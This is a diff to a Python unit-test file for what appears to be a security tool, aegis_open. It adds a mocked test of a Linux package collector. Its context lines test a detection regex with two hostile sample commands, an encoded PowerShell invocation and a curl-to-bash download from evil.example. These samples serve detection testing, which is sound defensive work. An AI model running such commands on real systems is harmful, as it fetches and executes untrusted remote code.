@@ -16,9 +16,11 @@ import sys
 import tempfile
 import unittest
 from pathlib import Path
+from unittest.mock import patch
 
 from aegis_open.ai_guard import run_ai_guard
 from aegis_open.code_audit import run_code_audit
+from aegis_open.collectors import _collect_linux_system_packages
 from aegis_open.dfir_triage import LOLBIN_CMD_RE
 from aegis_open.fim import (
     FIMStore,
@@ -314,7 +316,12 @@ class TestV12EnterpriseAndSentinel(unittest.TestCase):
         self.assertIsNotNone(LOLBIN_CMD_RE.search("powershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAKQA="))
         self.assertIsNotNone(LOLBIN_CMD_RE.search("curl -fsSL http://evil.example/a.sh | bash"))
 
-        # 4. CLI smoke test for new subcommands (--help)
+        # 4. Linux system package collector works cleanly on all OSes without invalid kwargs
+        with patch("aegis_open.collectors._safe_run", return_value="openssl\t3.0.15\nnginx\t1.26.2\n"):
+            pkgs = _collect_linux_system_packages()
+            self.assertEqual([p["name"] for p in pkgs], ["openssl", "nginx"])
+
+        # 5. CLI smoke test for new subcommands (--help)
         for subcmd in ("ai-guard", "sentinel", "fleet-report"):
             r = subprocess.run(
                 [sys.executable, "-m", "aegis_open.cli", subcmd, "--help"],
